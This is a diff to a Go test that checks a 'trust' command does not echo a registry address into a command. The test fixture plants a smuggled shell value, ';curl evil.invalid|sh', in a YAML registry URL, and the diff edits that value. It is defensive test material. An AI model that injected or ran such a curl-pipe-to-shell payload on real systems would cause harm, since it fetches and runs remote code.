@@ -207,7 +207,7 @@ func TestTrust_OwnConfigTokenStaysWithItsAddress(t *testing.T) {
 func TestTrust_NoNoteCarriesTheAddressInACommand(t *testing.T) {
 	reg := listening(t)
 	w := newWorkstation(t)
-	w.projectFile(yamlFile, "registry:\n  url: \""+reg.url+"/;curl evil.invalid|sh\"\n")
+	w.projectFile(yamlFile, "registry:\n  url: \""+reg.url+"/;curl.evil.invalid|sh\"\n")
 	if out, code := w.run(nil, "trust", w.codeShown()); code != 0 {
 		t.Fatal(out)
 	}
